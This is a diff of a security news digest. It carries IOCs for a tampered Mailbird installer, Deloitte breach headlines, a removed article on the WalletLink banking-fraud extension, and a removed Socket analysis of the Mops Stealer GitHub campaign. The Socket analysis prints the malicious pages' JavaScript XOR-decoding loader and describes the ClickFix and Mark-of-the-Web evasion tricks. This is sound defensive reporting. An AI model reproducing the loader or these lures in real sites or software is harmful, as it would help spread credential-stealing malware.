-Mailbird's notice provides IT teams with three indicators and explains what each one shows.
-
-Domain: bleakmidnight[.]com, the primary malware domain. Block outbound connections to it from every application, not only browsers, and search endpoint, DNS, and proxy logs to find computers that need investigation.
-
-Domain: addwfdf[.]jkiuy[.]shop, which was built into the malware but whose use is unconfirmed. Monitor it as a secondary indicator, not as evidence of confirmed communication or data exposure.
-
-SHA-256: 67d9798210bc4cd697856a794d58589d9a2209254bf036e773c282ab328ce91a, the tampered 64-bit Windows installer. Block the file by this hash. Genuine 4.38.2 installers carry the same version number but are different files.
-
-Blocking domains for non-browser applications in Microsoft Defender for Endpoint requires Network Protection in block mode, the notice adds. A matching log entry is a reason to investigate, not proof that information was accessed or copied out, and a computer with no match can still have been compromised, especially where logs are incomplete.
-
-The notice gives no hash for the modified in-app update package.
+Evidence: aggregator · single source · no text
 
 ### [UK Holds Largest Ever Cyber-Attack Exercise](https://www.infosecurity-magazine.com/news/uk-holds-largest-ever-cyberattack/)
 2026-12-14 · Infosecurity Magazine
@@ -13877,14 +16003,6 @@ Xavier Mertens (@xme) Senior ISC Handler | SANS Principal Instructor | Freelance
 2026-12-14 · Google News: Deloitte · Deloitte
 Evidence: aggregator · single source · no text
 
-### [Deloitte payroll data breach exposes US employee information](https://news.google.com/rss/articles/CBMiugFBVV95cUxORUNPQjl3UzBDQTlQUDlxWWx6RlRfU0NOQjZMUzJvRlJXOGZEdUVkMDQ3bk03aWJjY1VhUFRWMzg4aXN5LTJobTFDRUNxSkR6aFkwVVZzOTdwRnlwWjBJeGQ2d05KOWtpWkdxeDJzMDdlVF9mRUdJS1E4TjNPTE1sb1FLZ2swZGQ2M0tUenZqa2FhRXZsdXF4Q2JwcEZWZHdjdlU5THVIVlItWTJlTnhvMEtOMEw1UWhCMnfSAb8BQVVfeXFMT1lDcDhaaERRa1h2VXFEM29nX25tajc3VV9jZnQtT0dpeEw2dFphcHRkLTNFSjcwZHBGVE9hWWV5UWpHOGl5TVdnNHVIdGdHZUstSTVwUFRZWmY3S1NGdWo2SllRNkw1N0oxM2FlZnkxdGtLcFVERlpSRWRrYWJLcDBSSW5xYUN4aUVFbnkwRGJCVVlBQVR5eUYzbG9vYXZPdEp6Z3oyRllCY0FyMWhUdzRzdndGSnBTaHBQM29DZVE?oc=5)
-2026-12-14 · Google News: Deloitte · Deloitte
-Evidence: aggregator · single source · no text
-
-### [Deloitte hit by cyberattack: What we know about the breach of employee payroll data](https://news.google.com/rss/articles/CBMi0gFBVV95cUxOWFJHek5mNkQ2LUhwaGJiTndXYWlHNkVDelg3MjhISDhOV2VGOGQ0Z0lZMHR4VGNLdFJjLUJBTUlIOF8tdmlyekw4MWROLWlSeFljQWpva0FDeENYUHJjQzBDZXRydGlKbVpTTXlwTVJNWTF5M3RUUE9fTWliVGtxcS1VSjZIRjF2cjJwZXp5LUdTa1RlVzVXYm4za05HcEZQSlBuR2dJcElRbWhaZzdRcktTVFU0WlVWTTktOGJQSHQ2Wk9hWVd4aXNiMEJodjdQX0E?oc=5)
-2026-12-14 · Google News: Deloitte · Deloitte
-Evidence: aggregator · single source · no text
-
 ### [What is ARTEX? A cybersecurity expert explains hackers’ new AI-powered tool](https://news.google.com/rss/articles/CBMirAFBVV95cUxOcXpTWFZYdV9WWC1uZWp0LWlaVkpYcUNDazZ5Z0E1cno5M1lOeS11MnJ1YU9INlJVdFZHVFZZbnZSdVJWOU5laFVkWkJWdHROY2Zua3RQaUhxaHppYXROYnhsLXZON3VrSG5tWHJXMmppQS1sNWZHQWpCczNCS0JDSHFzeVNpRUVyMjlNdHVteUo3SW4tRnItZEJWZ2htaEktOVRuNldpYzBJTDRF?oc=5)
 2026-12-14 · Google News: Trellix · Trellix
 Evidence: aggregator · aggregator only · no text
@@ -13948,6 +16066,10 @@ Okta’s response
 Our Security team has reviewed HashiCorp’s security bulletin (HCSEC-2026-64) and evaluated potential exposure across our infrastructure. We have confirmed that Okta and Auth0 platforms are not impacted.
 
 Okta and Auth0 production platforms and services do not rely on the affected HCP Terraform environment. HashiCorp has independently confirmed this assessment. We will continue to monitor HashiCorp’s ongoing investigation and provide updates if new material information is disclosed.
+
+### [Booz Allen Cybersecurity Benchmark Highlights Defensive AI Limitations as Autonomous Attack Capabilities Expand](https://news.google.com/rss/articles/CBMimgFBVV95cUxPYUdDY0NxU200VkFpaHJvaTVtTUw2eUVEelFqbmg2WmttVjljRXM2Q25DYWtacU9tRGRkb2pnVW9Kbi1LWUNxUTVCMl9sLXlrcFJoelNuNGtTYmdobkJZM1dXeXRWTVZjYjlVRnpsWnp5ZW5aY3E0M0NGQnl5ckJsR3FWQmhXRDVqYU4yWnFCN1lST3V0UmM1Ui1n?oc=5)
+2026-12-13 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
+Evidence: aggregator · aggregator only · no text
 
 ### [Cyberattack at Deloitte, one of the world's largest consulting firms](https://news.google.com/rss/articles/CBMif0FVX3lxTE53dnpLaFlGNUZyMWg1T1BReUpoSmtuOG81ZnR2YWJ3MGthdnlXbkR1MEVGeE5oWTd2Vkx5ZVcwOUpxb1VRMktDZEZ1Y3lVTTNiUUJZR3ROLVdiWnI2SjNkLU0wVk5zNXhZVDA1OUREdWxxM3hHQ1RrV1ZjdktMMmc?oc=5)
 2026-12-13 · Google News: Deloitte · Deloitte
@@ -14349,9 +16471,9 @@ Evidence: aggregator · single source · no text
 2026-12-12 · Google News: Deloitte · Deloitte
 Evidence: aggregator · aggregator only · no text
 
-### [Deloitte US payroll records accessed in September cyber breach; personal data of some employees affected](https://news.google.com/rss/articles/CBMikwJBVV95cUxQaXB0d0V6YlV4LWJvLW5UeW4wazA4dzdhVUhLQm1SQk1rSkROc2VSS2stVjVXQ1FEZnItYXlCYWtvWll4enljeTFvQmctV05ndHh2ZW4yaEcxeHJWaTVzR2tBUUtaNF83VnJ2cklGMF9ZS2FQRVRwSFhBbnNQVjVncS1GWHI0SHM0UGF4VXozRGJ3M3gtWGpTTXQ4M2dlV1pQSFJ3ZWFEQmFFU0xZMTJ5Zzk2NzZONFU3MFNDMkRxbWJiLXlJaHB0TEFINEEyZndBSk9tUWRWdVdBQ010T0hNT3BZdTFuRjJGV0JSeG1NTVE3WllZNTREdDBWQmZDanhMTnNIVGpET1JudTJOXzY4d2dma9IBmAJBVV95cUxNd3F5SWpBbjBLZG1zZVhzZnFJUE5BRVhvOW5FbDBYRUQxN0UyWlRLa0dMQjlwdVNjRGpUeFB4dG0tOEFwQ0JFY3A1X2VXTlNRck1FTkJ2X05nbHo5bnBlZFhWazZvM0lDamVOVlJEb2xOMUE4NElKd3BCRWRjQmN2UFpkVGRTSmsxaDNWbWtnVGw4OVdLZkZTWHFIdTJYNkk4NFM2Z1hibzlOMTJvUkc1WGxHRWFaQUxhQmtUWHZmUG5Nc3BUS3hRU1pKZWd0NlkxWVp4RmVoTUZqZTM1OENiQXQ4SEg5VWZwM25kTXlFalNjaDhsNk9hbXJ6akZnbnJtUFE2ZlppTTE0XzlVV19KYl9qWEpLcnds?oc=5)
+### [Deloitte reports cybersecurity breach, US employee payroll data affected](https://news.google.com/rss/articles/CBMizAFBVV95cUxNbzZwZVhJY3pTSWJEWTBPQ201ZVV2VGdTQ3RJb3dnX3psY2NuM0pMUHFrTlFWUkVwLUdFdlU0NEszSWRHSjFzbnp2b0FkYXF2LVI3N3NiNzhuUjI3Vl9zMDJBcHRRVW1WWHhvQU5wcHlpOHM1ZmlDaS1NVERiWjVwbTVFRUY2eWg5b01LNDFYcVowWDlnbC1yV281QkFlNXlQMXBEcUE2TlhTSE1KdzNRVW9fMjNrQ1dDV3laUzRqSXJhdmRRRzRwLXRsVkrSAdMBQVVfeXFMT0FNUTdjYlFMQ0hOTlc2LW5rYy1zLVYwQ291OWJaRm5Ic3ExVzVscEtGdm5pVkFkSGMxMnFTdk4tR0RaM2R5anhCeDVIWVpfZmFqeWRSSy1oV1ZReXJNWE5LU2V0ZnZPY3FYZWY2MXlQWG5LSHlXdmdUamgwUFN4YUVyQ24tQ2l2SEMyREdJM1M2WkE1ajBEd0plWGdPdWVNYVdlczVtaGlTQTJ6TTY3OUxad2otN01iTmxka250YS1WVDhjYzJXWjlIZGNCTTBTZGtKWQ?oc=5)
 2026-12-12 · Google News: Deloitte · Deloitte
-Evidence: aggregator · aggregator only · no text
+Evidence: aggregator · single source · no text
 
 ### [Texas unemployment portal still down; experts discuss potential AI-assisted attacks](https://news.google.com/rss/articles/CBMitgFBVV95cUxPNzdxZW1fcmJwLW5Cdy1GVW1TSkx4ZWRlZTllbUllUWFrdmVtZENfS3Q5TU1fR3cxSkFCZlV2X2Y4NDY3TXF4ekFzYUkwUVBxSnFnR0ZYN2dhZjd2amp3NDNMQi02MW5sSWNaNG5JdnJPeElsTGFxQ2dtR05RRXBuWnZYM19VcVZ0ajFYVDdGVUZzSnVINkNiREY3T3NTT3haN2s3cks3Mm4yUzFsejM3aXhqckNhdw?oc=5)
 2026-12-12 · Google News: NCC Group · NCC Group
@@ -14723,7 +16845,7 @@ MyApp spawning shell/curl probes. A later curl-to-osascript chain would mean the
 2026-12-11 · Google News: Deloitte · Deloitte
 Evidence: aggregator · single source · no text
 
-### [Deloitte says US employee payroll data affected by cybersecurity incident](https://news.google.com/rss/articles/CBMiygFBVV95cUxQY1djajJmMmg3bG41NkUzUVd6bDdaT0tNOXQzbnpxeFRWYjFvYUZkZ0pZQWRjMENod3l6X01aQ1VIbzZWNDdkRXktLUd0bV9OM0FzYV9FYjhCTmgxWUhxOXZFaEJPZFY2ME1ITm5PZ096RnJSNGgyYVk1TXQwVTZkQzdqN3U2d3pwOG1XUDdqYXFlQVhaN2dhd1JiZkJKZ2w5elVqVjUtU0hhbFU2NmZDak1OSGwxRDdYektzdnBBamcyeUtRbHYyUzF30gHPAUFVX3lxTE1MWDU4Zl80OEYxdkc5d2FRbno5aTdlUklVcXptaEhDQklTQmEzNUoyTmIwTXoxaFZUanQ0bmQ2VXpHejc1T3JJaTRWTlFaMFcwcml0YjRHRVltckJjck1GY3NDUW8yaDRaZVUxV09vbEk5RW90RDZidXdqbXBYeXprbVlIbmg1VDBkWFZNTHpwcW1jV0Vla3Z2TVlzOFZhTDhZdHRtY2FZbGQ2ZzQ5SmdwbGwxaEp6TEhPWmpoeE1WZ3VHTjlXcEpyaUx6dFYwTQ?oc=5)
+### [Deloitte says US employee payroll data affected by cybersecurity incident By Reuters](https://news.google.com/rss/articles/CBMiygFBVV95cUxNUXlzQ2d1RmRodENKVEx1ZXJ5UV9ma3YybDhCTlVGVG9WYkh2RTBuRWk2MnREbTNvelVEYTg4WExQQTRsNVh4d1BFYW91UDFyci10UW12S3NKZ3FMaURwbmI1SEFydm5mSEpsRlJMcXdtUFJqY09HYlhOMUdZN0VCQ1JNem5nVDRmbElyQzN6Vjk3TVFEMlpTa21WNTRrS0NDU1J6Y0pYYWlZeTNyZC01MlhabF83NXZMbk96NDZGbkNldm5CYW1ib0N3?oc=5)
 2026-12-11 · Google News: Deloitte · Deloitte
 Evidence: aggregator · single source · no text
 
@@ -16766,88 +18888,6 @@ SHA256: a31f222fc283227f5e7988d1ad9c0aecd66d58bb7b4d8518ae23e110308dbf91 MD5: 7b
 SHA256: f4b1f888f29faa7fbec180f42bdc78596e8a8b908c0a6e6c419933703c81df85 MD5: 95a6a4b638cfdfbe3afc883d593a1f87 Talos Rep: https://talosintelligence.com/talos_file_reputation?s=f4b1f888f29faa7fbec180f42bdc78596e8a8b908c0a6e6c419933703c81df85 Example Filename: index-DvsLmbh3.js Detection Name: W32.F4B1F888F2-95.SBX.TG
 
 SHA256: d0538b83b2356dd4a81141847c0e2caebe4dc8f170be8dd5088efdca948e82b1 MD5: 55e7909c346b43870512988da1c3a911 Talos Rep: https://talosintelligence.com/talos_file_reputation?s=d0538b83b2356dd4a81141847c0e2caebe4dc8f170be8dd5088efdca948e82b1 Example Filename: service-worker.js Detection Name: W32.D0538B83B2-95.SBX.TG
-
-### [Malicious Chrome extension secretly redirects your bank transfer](https://www.malwarebytes.com/blog/threat-intel/2026/12/malicious-chrome-extension-secretly-redirects-your-bank-transfer-to-attackers)
-2026-12-10 · Malwarebytes Labs
-Evidence: first-party · single source · full text
-
-> The researchers discovered two distribution methods for the extension: The fake invoice
-
-.kadence-column496721_494eb6-65 > .kt-inside-inner-col{padding-top:20px;padding-right:20px;padding-bottom:10px;padding-left:20px;}.kadence-column496721_494eb6-65 > .kt-inside-inner-col{column-gap:var(--global-kb-gap-sm, 1rem);}.kadence-column496721_494eb6-65 > .kt-inside-inner-col{flex-direction:column;}.kadence-column496721_494eb6-65 > .kt-inside-inner-col > .aligncenter{width:100%;}.kadence-column496721_494eb6-65 > .kt-inside-inner-col{background-color:rgba(255, 229, 229, 0.83);}.kadence-column496721_494eb6-65 > .kt-inside-inner-col:before{opacity:0.3;}.kadence-column496721_494eb6-65{position:relative;}@media all and (max-width: 1024px){.kadence-column496721_494eb6-65 > .kt-inside-inner-col{flex-direction:column;justify-content:center;}}@media all and (max-width: 767px){.kadence-column496721_494eb6-65 > .kt-inside-inner-col{flex-direction:column;justify-content:center;}}
-
-In this article
-
-WalletLink can change the recipient and amount of a bank transfer
-
-Researchers identified 14 banking applications targeted by WalletLink
-
-Check the payee, account number, and amount in your banking app before approving a transfer
-
-Imagine you log in to your bank, enter a payment, and approve it. Everything looks right. But the account number that reaches the bank isn’t the one you typed. The amount may have changed, too. That’s how Cleafy researchers describe WalletLink, a fraud kit built around a malicious Chrome extension.
-
-The researchers discovered two distribution methods for the extension:
-
-The fake invoice. A phishing email carried an attachment that used a misleading double extension, .pfd.js. Opening it started a hidden PowerShell process. That process changed Chrome’s policy settings to make the extension look like it had been installed by an administrator.
-
-The fake bot check. This chain uses ClickFix social engineering. A web page shows a fake verification that appears to fail, then tells you to press Win+R and paste a command it has already copied to your clipboard. That starts a PowerShell process that installs the extension. The installer approves Chrome’s “Add extension” prompt with simulated input, so the victim never clicks anything.
-
-The WalletLink extensions the researchers found had names starting with “Cloud” followed by a random string. Their capabilities included:
-
-Reading what you do in the browser and changing what you see on the page.
-
-Stealing cookies, OAuth tokens, and credentials.
-
-Reaching beyond the browser through Chrome’s native messaging feature, which lets the extension talk to a helper program on Windows. Through it, attackers can run commands on the PC.
-
-Keeping a live connection open so a human operator can watch your open tabs, run commands, and put fake screens in front of you.
-
-The researchers found that the code used to change what you see on a banking site was specific to that site. As they put it, “every module is purpose-built for its target.”
-
-These modules can:
-
-Swap in the attacker’s account details when you confirm a transfer, sometimes changing the amount, then mask later screens so you still see the details you entered.
-
-Steal logins and trick you into revealing details used to verify your identity. One variant even replaces the bank’s support phone numbers so you call the attackers.
-
-Use operator-driven overlays to show fake wait screens, one-time-password prompts, or lock screens while your login is used elsewhere.
-
-Block clicks on receipt download buttons and shows a fake error so you can’t save the confirmation PDF that would reveal the fraud.
-
-How to protect yourself
-
-WalletLink bypasses the Chrome Web Store and its reviews, and also does not use the Manifest V3 limits. So those protections are out the window. So, it’s mostly up to the user to stay safe:
-
-Never paste a command into the Run box, PowerShell, or Terminal because a web page tells you to.
-
-Be careful with unexpected emails and attachments, even from senders you know.
-
-Check your installed extensions for anything you didn’t add, especially names starting with “Cloud.” If you find WalletLink, removing the extension alone isn’t enough. Cleafy recommends wiping the PC and resetting affected passwords from a clean device.
-
-If your bank asks you to approve a transfer through a separate channel, such as its mobile app, check the payee, account number, and amount against what you meant to send. If anything differs, decline the transfer and call the number on the back of your bank card.
-
-Use an up-to-date, real-time anti-malware solution to detect and block malware.
-
-Malwarebytes Premium blocks WalletLink. Browser Guard also blocks domains used by the attackers.
-
-IOCs
-
-Domains:
-
-sport9green2026[.]com
-
-cnd-lin-2026[.]com
-
-I5m[.]org
-
-cdn2[.]info
-
-Extension SHA-256:
-
-1a2d3bfcf63ebe6cd09484272fed35cf8f3eac2ddccd69a840cb016ebba1df02
-
-“One of the best cybersecurity suites on the planet.”
-
-According to CNET. Read their review →
 
 ### [SantAI Fraud: How Stolen Data and AI Make Christmas Scams Harder to Spot](https://www.rapid7.com/blog/post/ai-fraud-stolen-data-strengthening-christmas-scams)
 2026-12-10 · Rapid7 Blog · Rapid7
@@ -23337,1168 +25377,6 @@ Auditing the Gatekeepers: Fuzzing “AI Judges” to Bypass Security Controls �
 
 One long sentence is all it takes to make LLMs misbehave – The Register
 
-### [Over 3,500 GitHub Repositories Distribute Mops Stealer Through Fake Software Downloads](https://socket.dev/blog/github-mops-stealer?utm_medium=feed)
-2026-12-07 · Socket
-Evidence: first-party · single source · full text
-
-> To avoid automatic detection, the threat actor password-protected each of these ZIP archives, placing the password within the README
-
-In the days leading up to the Thanksgiving holiday in the US, Socket Threat Research identified hundreds of GitHub accounts used to distribute Mops Stealer, a relatively new infostealer family. The malware steals credentials from web browsers, crypto wallets, gaming services, chat clients and AI providers, as well as VPN and server passwords. In total we identified more than 3,500 malicious repositories across more than 350 accounts.
-
-We discovered the campaign through hundreds of GitHub repositories whose Pages sites used JavaScript to decode hidden content and reveal download links. These repositories had varying descriptions and titles but shared the same basic template and code. Each repo referenced a popular game or application: Roblox scripts, game cheats, cracked software, local AI tools, emulators and crypto trading bots. Many also targeted specific languages, such as Turkish, Polish, German and Brazilian Portuguese. Each also contained a README.md with similar images and nonsensical technical descriptions. In each repository, the code was an encrypted redirect to download a ZIP archive. To avoid automatic detection, the threat actor password-protected each of these ZIP archives, placing the password within the README.md and the download page.
-
-Nearly all of the accounts whose registration dates we could see were created in batches between June and September 2026 and then left unused for about two months. Nearly all of the malicious repositories were created within a 22-hour window on 24-25 November, as the accounts forked each other's repositories more than 3,400 times. The original repositories gained up to 206 stars within a day, and automated commits ran every hour to make them appear actively maintained. A few older accounts with prior, unrelated projects also began hosting the malicious repositories on the last day, and appear to have been compromised.
-
-Each GitHub attack is built the same way:
-
-The repository has a detailed README with varying feature tables. Each repository also publishes a GitHub Pages site at <account>.github.io/<repo>/.
-
-The Pages site has five nearly identical pages: index, setup guide, config presets, 2026 changelog, and a “win64” ZIP archive. The visible text of each page is stored as \uXXXX-escaped, exclusive OR (XOR)-encrypted data in hidden <span> elements, and a short script decrypts it in the visitor's browser.
-
-The download from a decrypted page links to a release asset named <repo>-v1.2.x-win64.zip, usually on the GitHub releases page of the lure's original repository. More than a quarter of the pages instead link to the release of a different lure. The page also gives an archive password: 2026.
-
-The password-protected ZIP archive is about 5 MB and contains <Product>_Setup_x64.exe, README_QUICKSTART.txt and package.json, along with a few filler files.
-
-In all, we noted 104 uniquely named ZIP archives, from more than 500 repositories, all carrying the same Mops Stealer installer. The file analyzed in this post, Blox_Fruits_Script_Keyless_2026_Setup_x64.exe, came from a Blox Fruits GitHub Pages lure, one of the earliest confirmed lures in the campaign. The rest of this post unpacks the various layers of the executable from malicious stub to embedded command-and-control (C2) controller.
-
-Mops Stealer is a recent family. In September, f4n6 analyzed a variant of the same malware with different infrastructure. On 26 November, the day after our scan ended, AIR Security reported on a separate campaign spread through fake AI coding skills on GitHub, using the same infrastructure that we found. Both reports describe the malware delivered as a fake libcurl.dll. In early November, STEALINT profiled an earlier version of Mops Stealer that started with a malicious PowerShell script. The campaign we tracked here uses a new Rust stub and game-themed lures.
-
-Initial GitHub Lures #
-
-The attack campaign spread across hundreds of nearly identical repositories, all containing the same structure and style. Almost all were forks of repositories from other accounts with the same encrypted payloads. As shown below, each GitHub repository contains files in multiple formats, metadata and an encrypted payload.
-
-At first glance, the repo appears substantial with content suggesting it is an established program with documentation and support. Instead, each file contains generic content apparently generated for that repo. For example, the Go code in all repos follows the same structure as tower-defense-x-beta-script’s file below:
-
-// Package towerdefensexbetascr provides Tower Defense X Beta Script (tower-defense-x-beta-script) Windows 10/11 x64 runtime utilities. // Official build: hxxps://github[.]com/JoaoSchaefer973/rob-run-cheat-mod-menu-2026/releases/download/v1.2.0/rob-run-cheat-mod-menu-2026-v1.2.2-win64.zip package towerdefensexbetascr const Version = "v1.2.2"
-
-The malicious portion of each repo is found within the various HTML documents, which contain a unique set of metadata and an embedded payload. This metadata uses JSON-LD to store fake values for a SoftwareApplication schema. The hundreds of malicious pages strictly follow coding best practices, suggesting that they were created automatically from a template.
-
-The real content of the attack is found in encrypted data within the HTML body. Each HTML file contains various hidden data <span> elements that hide their contents using display:none. These data elements have IDs that share a random prefix and a sequential last digit, such as sp04c18b0 to sp04c18b4.
-
-Each span contains a long sequence of escaped Unicode characters that is decrypted by the code below. This code reads these span elements in sequential order, converts the text from Unicode bytes to hex, and then performs a simple XOR decrypt. The XOR key is random binary data that is stored as Base64, as seen in this code fragment from JisungDiaz447/blox-fruits-script-keyless-2026/docs/index.html.
-
-<script> (function(){ var p=[],i,el;for(i=0;i<5;i++){el=document.getElementById('spa67257'+i);if(el)p.push(el.textContent);} var s=p.join('').replace(/\\u([0-9a-fA-F]{4})/g,function(_,h){return String.fromCharCode(parseInt(h,16));}); var b=atob(decodeURIComponent(s)),u=new Uint8Array(b.length); var k=Uint8Array.from(atob('628ntrNlkZdyUxrvanq+wTV5oXuC84lwoFclpQ9wLhDxuKOA6dJlejiKJvy/TjbF'),function(c){return c.charCodeAt(0);}); for(i=0;i<b.length;i++)u[i]=b.charCodeAt(i)^k[i%k.length]; var d=new TextDecoder('utf-8').decode(u); document.body.innerHTML=d; var sc=document.body.querySelectorAll('script'); for(i=0;i<sc.length;i++){var ns=document.createElement('script');ns.textContent=sc[i].textContent;document.body.appendChild(ns);} })(); </script>
-
-The end result is HTML that renders a link to the malicious ZIP archive and its password. Additionally, this is the sole content that is rendered when visiting the repo’s Pages site.
-
-Each page links to a password-protected ZIP that is named after the theme of its respective repo, all with a ZIP password of 2026. The contents of each ZIP vary slightly but all contain a README_QUICKSTART.txt document and a themed executable. Each readme contains the same basic instructions, sometimes referring to a settings.json that may not exist in the archive:
-
-=== Blox_Fruits_Script_Keyless_2026 (Windows 10/11 x64 Official Portable Release — Build 4f763732e368) === 1. Extract all files from this archive into any folder (Archive Password: 2026). 2. Run `Blox_Fruits_Script_Keyless_2026_Setup_x64.exe` as Administrator. 3. Optional runtime parameters can be configured in `config/settings.json`.
-
-The wider campaign #
-
-The Blox Fruits lure analyzed within this post is just one repo among hundreds. Every ZIP we downloaded contained the same Mops Stealer installer. The attacker’s efforts were focused on the hosting repositories: hundreds of GitHub accounts, prepared months in advance, launched in a burst of less than a day, and dressed up to look popular, active and local.
-
-Months of preparation
-
-GitHub had already deleted many of the accounts before we could see when they were created. Of the roughly 200 we could date, nearly all were registered between June and September 2026, most of them in three batches: about 40 between 30 June and 5 July, 13 on 30-31 August, and 126 between 17 and 21 September. The accounts then went dormant but accrued age to look less suspicious. The median account sat idle for 66 days before its first lure appeared, long enough to avoid looking brand new.
-
-The handles follow one pattern: a first name or surname followed by digits, such as joanr856 and henderson04771. Almost none have followers. To look like ordinary developers, about 200 of these accounts also hold forks of a total of 3,000 legitimate open-source projects.
-
-Under a day to launch
-
-One of the first confirmed lures, JisungDiaz447/blox-fruits-script-keyless-2026, which was the source of the sample in this post, was created at 08:56 UTC on 24 November. Release ZIPs were published that evening, and at 19:07 UTC the accounts began forking each other's lures. Of the malicious repositories we found, 95% were created in a single 22-hour window, which ended at 18:23 UTC on 25 November.
-
-The forking was automated. At its peak, 162 forks were created in one minute. In one wave, 65 accounts forked a German-language ComfyUI lure 77 times in 55 seconds, starting seconds after the source repository was created. More than 300 accounts did the forking, and the typical account forked 10 different lures, so each new lure drew on the same shared pool of accounts.
-
-The chart below demonstrates this by showing the spikes of new repos being created, in orange, and the overwhelming amount of corresponding forks. Additionally, the periods of new malware bundles being created and published, were seen just before the fork spikes.
-
-Dressing up the repositories
-
-Unusual or malicious repositories are typically easy to spot because they are just temporary file-hosting pages. Without documentation, activity or stars, there are no signs that the repository’s content is trustworthy. The operators addressed each of those signals:
-
-Popularity. Within a day of creation, the source repositories averaged 75 stars, up to 206, and 12 forks, with some over 50. The forks themselves had no stars. In the star events recorded in GitHub's public archive, most came from the campaign's own accounts.
-
-Activity. Each lure repository we inspected runs a GitHub Actions workflow every hour. It commits a meaningless change with a message such as refresh fix #3976, so the repository always shows as recently updated.
-
-Reach. The lures cover what people search for in free or unofficial versions:
-
-Theme
-
-Example repository names
-
-Roblox scripts and executors
-
-blox-fruits-script-keyless-2026, grow-a-garden-script-roblox-macro, 99-nights-in-the-forest-script-2026
-
-Game cheats and mods
-
-cs2-cheat-external-esp-triggerbot-v2, valorant-colorbot-triggerbot-indir-tr-2026, fortnite-hwid-spoofer-eac-battleye-cleaner
-
-Cracked software
-
-adobe-acrobat-pro-2026-x64-suite, fl-studio-2026-serum-2-producao-musical-pt, autocad-2027-revit-bim-arquitectura-suite-es
-
-Local AI tools
-
-comfyui-0-46-flux-local-ai-generator-de, ollama-anythingllm-lokalne-studio-ai-konfiguracja-pl
-
-Crypto bots
-
-polymarket-trading-bot-clob-arbitrage, shuriken-solana-evm-sniper-bot
-
-Emulators
-
-shadps4-0-21-pcsx2-portable-oyun-emulator-paketi-tr, nsp-box-switch-recompiler-pc
-
-Many names carry a language marker for a specific audience: Turkish, Polish, German, Indonesian, Vietnamese, Korean, Brazilian Portuguese, Spanish, French, Japanese, and Italian.
-
-We downloaded 104 of the lure ZIPs. Each has its own file name, its own hash, and its own build ID written into package.json and README_QUICKSTART.txt. Inside, all 104 contain the identical executable, renamed to match the lure. GitHub counted at least 2,446 downloads of the ZIPs we could see, though it is not possible to determine how many of those led to an infection. Those ZIPs had been public for a day or less when we counted.
-
-Built to survive takedowns
-
-Removing a single repository leaves the rest of the operation running:
-
-Forks are complete copies. Each fork keeps the Pages site, so it keeps serving the decrypted download link.
-
-Lures point at each other's payloads. More than a quarter of the lures we inspected download a different lure's ZIP. A German ComfyUI page, for example, delivered the ZIP from a Monster Hunter Wilds lure.
-
-GitHub was already removing campaign content while we mapped it. By the time our scan finished, 36 hours after the first lure, 112 repositories and more than 150 accounts were gone. Thousands of copies were still live. Taking the campaign down means following the fork networks and the release hosts together, not reporting repositories one at a time.
-
-Several signs point to a small operation running a shared toolkit:
-
-One template. Every lure uses the same five-page site. 111 sites across 46 lure families still contain file names from an older "Nezur" Roblox-executor lure, so the template was copied from lure to lure and only partly renamed.
-
-One commit script. Commit messages follow a few fixed templates, such as Initialize <repo> architecture, documentation, and CI workflow.
-
-Shared identities. Commits are signed with throwaway Hotmail, Outlook and GMX addresses. Thirty of these addresses appear in more than one account's repositories, and one appears in six.
-
-Not every account was theirs. Four accounts registered between 2020 and 2024 began hosting lures within two hours of each other on 25 November. At least two had earlier, ordinary personal projects. Their lure commits carry the owners' own names, which suggests they were taken over rather than created for the campaign. We are not naming them here.
-
-In total we found at least 3,560 malicious repositories, more than 3,400 of them forks of just over 100 original lures. They span more than 350 accounts and 220 lure families. These are lower bounds, because our scan saw only what GitHub was still serving on 25 November. Appendix C has the full breakdown.
-
-As noted above, each of these malicious repositories was responsible for serving a password-protected ZIP to the viewer. Once downloaded and opened, each contained a malicious executable that launched a series of malware.
-
-Analyzing the Initial Malware Stub Executable
-
-Each executable found within the hundreds of ZIP archives is essentially the same malware, so one was used here for analysis purposes.
-
-File Name : Blox_Fruits_Script_Keyless_2026_Setup_x64.exe File Size : 8,230,223 MD5 : eaf076cc15a3e247fbba3687817919dd SHA1 : 65e7c633d8379100b66411a57994d9b6ad75bbb0 SHA256 : 548bf4f4baf538e7edab61afa5d56aa0e7fd1b55c23dae3b0670b1a9a66d6a53 Magic : PE32+ executable for MS Windows 6.00 (GUI), x86-64, 6 sections Import Hash : 8ef73520e5e42f4419f731430f9599fc Compiled Time : Tue Jan 10 19:39:17 1984 UTC PE Sections (6) : Name Size SHA256 .text 223,232 9d6c01045e1c9fc123b8d1a1060fe35b51fe773a8d65e37aa73ff4f793ee4c6b .rdata 47,104 069f45ef5f0a5cbff4913d010e552428ec4b748ae5d7b80a3cac9d12548b6b38 .data 512 094a99e2500872ca250f3fab599eed49a9b549f75cf0c98bac59a8fc3e5a22a9 .pdata 6,144 be5e9d122df369c4f1aea79f15debe90d3e00423d1d7eaae8cd6b190086cc2b1 .rsrc 1,090,048 7ddf19248b5808b3b94172e4007c5eb1b139a7d2d3c46c6d0e1a0b1e515c5b67 .reloc 1,024 3c3717a6fd38426bf0d1c3ffa0dbb515f6ffc761f7cf2a747c4997c09b540a89 + 0x14e400 6,861,135 d27b32779ed2833064973c223477006cb26e399c3fd99c6fd28f47566650985e Version Info : 0000 (Language Neutral) / 04b0 (Unicode (UTF-16LE)) FileVersion : 0.1.0 ProductVersion : 0.1.0 InternalName : Client FileDescription : Standard App (225a79b7) OriginalFilename : Client.exe ProductName : Standard App
-
-The notable features that immediately stand out are that it has a fake compilation timestamp of January 1984 and also has an extremely large amount of data at the end. This overlay, the term for data appended to the end of an executable, contains almost 7 MB of seemingly random data, similar to below. While many malware files contain large amounts of random data to avoid hash comparisons or delay analysis, we found that this data has a purpose.
-
-The malware, written in Rust, describes itself as pe_stub, and that description has proven accurate. In a malware infection, a stub’s role is to prepare the environment and retrieve additional parts of the malware for execution. This could involve decrypting a hidden payload or downloading additional assets. Stubs can also download configuration files and create scheduled tasks for persistence, but this particular sample performed a few unique operations during the attack.
-
-The first unusual indicator was the malware deleting its own Mark of the Web identifier (:Zone.Identifier). This hidden value is stored as a Windows Alternate Data Stream (ADS) on executables downloaded from the internet, causing the operating system to ask users to verify that they want to run a newly downloaded file.
-
